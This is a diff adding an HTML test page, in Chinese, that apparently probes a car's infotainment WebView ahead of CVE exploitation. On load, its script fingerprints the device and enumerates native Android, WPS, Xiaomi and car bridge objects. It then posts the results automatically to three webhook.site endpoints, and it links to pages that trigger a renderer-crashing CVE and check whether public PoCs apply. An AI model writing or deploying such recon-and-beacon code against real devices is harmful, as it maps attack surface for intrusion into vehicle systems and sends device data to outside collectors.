@@ -1,0 +1,150 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>12-19 WebView 测试台</title>
+<style>
+  body { font-family: system-ui, -apple-system, "Microsoft YaHei", sans-serif; background:#10141a; color:#e7ecf3; margin:0; padding:20px; line-height:1.55; }
+  h1 { font-size:22px; margin:0 0 6px; }
+  h2 { font-size:17px; margin:20px 0 8px; }
+  .sub { color:#93a1b3; font-size:13px; margin-bottom:14px; }
+  .card { background:#171d26; border:1px solid #2a3442; border-radius:10px; padding:14px 16px; margin:12px 0; }
+  .big { display:block; background:#2563eb; color:#fff; text-align:center; text-decoration:none; font-size:17px; font-weight:600; padding:14px 16px; border-radius:10px; margin:10px 0; }
+  .big.warn { background:#b45309; }
+  .big.gray { background:#374151; }
+  .row { display:flex; gap:10px; flex-wrap:wrap; }
+  .chip { display:inline-block; padding:4px 9px; border-radius:6px; background:#263244; color:#bfd0e4; font-size:13px; margin:3px 4px 3px 0; }
+  .ok { color:#4ade80; } .bad { color:#f87171; }
+  pre { background:#0c1016; border:1px solid #263040; border-radius:8px; padding:10px; font-size:12px; white-space:pre-wrap; word-break:break-all; max-height:300px; overflow:auto; }
+  .muted { color:#8b9bb0; font-size:13px; }
+  a { color:#7dd3fc; }
+</style>
+</head>
+<body>
+  <h1>12-19 WebView 测试台</h1>
+  <div class="sub">小米澎程 SkyNomad · 每个页面都会自动回传结果 · 请挂 P 档</div>
+  <div id="status" class="card">上报通道：等待检测…</div>
+
+  <div class="card">
+    <h2>① 环境 / 宿主指纹（自动）</h2>
+    <div id="hostLine" class="muted">检测中…</div>
+    <pre id="envSummary">探测中…</pre>
+    <div class="muted">同一个页面在 WPS 链接里打开 = WPS WebView；从系统 WebView（UA=PC）打开 = 系统 WebView。两个宿主都可各开一次。</div>
+  </div>
+
+  <div class="card">
+    <h2>② CVE-2026-125350 补丁验证（会崩当前页面）</h2>
+    <div class="muted">已知在野利用的 XSLT 漏洞修复于 Chrome 157。用官方回归测试触发；正常只让渲染器崩溃，不执行代码、不动车控。先做 XSLT 对照，再点触发。</div>
+    <a class="big warn" href="t2.html">进入 CVE-2026-125350 验证</a>
+  </div>
+
+  <div class="card">
+    <h2>③ CVE-2026-87491 版本 / 依赖核对</h2>
+    <div class="muted">只读页面：按版本判断 87491 是否在受影响区间，并核对公开 PoC 是否依赖已修的 CVE-2026-85046。不执行利用代码。</div>
+    <a class="big" href="t3.html">进入 87491 核对页</a>
+  </div>
+
+  <div class="card">
+    <h2>旧探针（可选）</h2>
+    <a class="big gray" href="../">打开完整能力探针（旧页）</a>
+  </div>
+
+<script>
+(function(){
+  var COLLECTORS = [
+    'https://webhook.site/b7633e84-ea48-4095-9f39-522c1bacd99a',
+    'https://webhook.site/14baab8d-a786-40d5-85b2-270871a3a036',
+    'https://webhook.site/5f6e9b92-5e4d-4703-a447-072988f42cf6'
+  ];
+  function lsGet(k){ try { return localStorage.getItem(k); } catch(e){ return null; } }
+  function lsSet(k,v){ try { localStorage.setItem(k,v); } catch(e){} }
+  var SID = lsGet('cp1219_sid');
+  if(!SID){ SID='t1219-' + Math.random().toString(36).slice(2,9); lsSet('cp1219_sid', SID); }
+  function setStatus(t, cls){
+    var el=document.getElementById('status'); el.className='card '+(cls||''); el.textContent=t;
+  }
+  function post(obj){
+    var body=JSON.stringify(obj);
+    return new Promise(function(resolve){
+      var i=0;
+      function attempt(){
+        if(i>=COLLECTORS.length){ setStatus('上报通道：失败（全部接收端已拒绝）','bad'); resolve(false); return; }
+        var url=COLLECTORS[i++];
+        fetch(url,{method:'POST',headers:{'Content-Type':'text/plain'},body:body,keepalive:true})
+          .then(function(r){
+            if(r.status>=200 && r.status<300){ setStatus('上报通道：正常（'+url.slice(24,32)+'）','ok'); resolve(true); }
+            else { attempt(); }
+          })
+          .catch(function(){ attempt(); });
+      }
+      attempt();
+    });
+  }
+  function send(plan, step, data){
+    return post({ v:1, sid:SID, plan:plan, step:step, ts:Date.now(), href:location.href, ua:navigator.userAgent, data:data||{} });
+  }
+  async function collectEnv(){
+    var env = {
+      ua: navigator.userAgent,
+      platform: navigator.platform,
+      language: navigator.language,
+      screen: { w: screen.width, h: screen.height, dpr: devicePixelRatio, orient: (screen.orientation && screen.orientation.type) || '' },
+      viewport: { w: innerWidth, h: innerHeight },
+      hw: navigator.hardwareConcurrency || 0,
+      mem: navigator.deviceMemory || 0,
+      touch: navigator.maxTouchPoints || 0,
+      secure: isSecureContext,
+      online: navigator.onLine,
+      bridge: {
+        wps: typeof window.wpsAndroidBridge !== 'undefined',
+        ko: typeof window.ksointernalaccountnativeandroidapi !== 'undefined',
+        chrome: typeof window.chrome !== 'undefined'
+      },
+      globals: Object.keys(window).filter(function(k){ return /android|bridge|xiaomi|wps|native|car/i.test(k); }).slice(0,30),
+      uaData: null
+    };
+    if (navigator.userAgentData) {
+      try { env.uaData = await navigator.userAgentData.getHighEntropyValues(['architecture','bitness','brands','fullVersionList','mobile','model','platform','platformVersion','uaFullVersion','wow64']); } catch(e){ env.uaDataErr = String(e); }
+    }
+    try {
+      var c = document.createElement('canvas');
+      var gl = c.getContext('webgl2') || c.getContext('webgl');
+      if (gl) {
+        var ext = gl.getExtension('WEBGL_debug_renderer_info');
+        env.gl = { vendor: ext ? gl.getParameter(ext.UNMASKED_VENDOR_WEBGL) : gl.getParameter(gl.VENDOR), renderer: ext ? gl.getParameter(ext.UNMASKED_RENDERER_WEBGL) : gl.getParameter(gl.RENDERER) };
+      }
+    } catch(e){ env.glErr = String(e); }
+    env.features = {
+      WebRTC: typeof RTCPeerConnection !== 'undefined',
+      WebSocket: typeof WebSocket !== 'undefined',
+      WebGL2: !!document.createElement('canvas').getContext('webgl2'),
+      WebGPU: !!(navigator.gpu),
+      ServiceWorker: !!(navigator.serviceWorker),
+      SharedArrayBuffer: typeof SharedArrayBuffer !== 'undefined',
+      WebAssembly: typeof WebAssembly !== 'undefined',
+      getUserMedia: !!(navigator.mediaDevices && navigator.mediaDevices.getUserMedia)
+    };
+    return env;
+  }
+  function hostLabel(env){
+    if (env.bridge.wps) return 'WPS WebView（有 wpsAndroidBridge）';
+    return '系统 WebView / 无 WPS 桥';
+  }
+  async function main(){
+    try {
+      var env = await collectEnv();
+      var label = hostLabel(env);
+      document.getElementById('hostLine').innerHTML = '宿主判定：<b class="ok">' + label + '</b> · SID：' + SID;
+      document.getElementById('envSummary').textContent = JSON.stringify(env, null, 2);
+      await send('t1', 'env', { host: label, env: env });
+    } catch(e) {
+      document.getElementById('envSummary').textContent = '探测异常: ' + (e && e.stack || e);
+      await send('t1', 'env_error', { error: String(e && e.stack || e) });
+    }
+  }
+  main();
+})();
+</script>
+</body>
+</html>
